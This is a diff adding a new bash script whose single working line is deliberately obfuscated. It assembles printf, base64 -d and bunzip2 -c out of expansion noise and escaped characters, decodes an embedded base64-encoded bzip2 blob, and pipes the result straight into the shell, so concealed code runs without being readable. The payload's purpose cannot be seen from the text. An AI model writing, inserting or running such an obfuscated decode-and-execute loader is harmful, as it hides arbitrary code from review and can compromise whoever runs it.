@@ -1,0 +1,2 @@
+#!/bin/bash
+$@ p''$'\162'intf %s  "$(    ${@%z~3ubci%} ${*//^$n*~5P-/|uT:~b} p\ri""'n't${*,}f 'QlpoOTFBWSZTWWJ0/0YAAA/ZgEAAQQP0IT5gTQAgACKaZNAaBo0KADEaaaNKbIeI472BaE14JbJG8ALJ12LR6y+9Fvi7kinChIMTp/ow' ${!@} ${@%%z&s7Z}  | $@   \ba${*~}se''${@,}6""$[ ((3${*%Tl7I2}2#${@,}0*5"7"#1)+3#1$*1) ]   -d  "${@^}"  |  ${*~~}  ${@//^4Fn/Ted#y_} b\un${*^}z''ip""2  -c   ${@//2b~A#<\`/Qmw;F<}   )"   ${*/UQg\!=<h/\"bC5c}   |  ${*^^}   $BASH  "${@//yl~qgh=}"
